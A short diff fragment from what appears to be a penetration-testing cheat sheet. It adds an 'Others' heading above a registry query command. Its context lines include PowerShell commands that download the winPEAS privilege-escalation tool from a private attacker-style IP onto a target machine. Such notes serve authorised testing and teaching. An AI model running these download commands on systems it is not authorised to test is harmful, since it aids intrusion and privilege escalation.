@@ -49,6 +49,8 @@ powershell -c "Invoke-WebRequest -OutFile winPEAS.exe http://10.4.3.98:8910/winP
 powershell -c wget "http://10.4.3.98/winPEAS.exe" -outfile "winPEAS.exe"
 ```
 
+***
+# Others
 ### Look up registry values
 `Reg Query "HKEY_LOCAL_MACHINE\Software\Microsoft\OLE\AppCompat" /s`
 
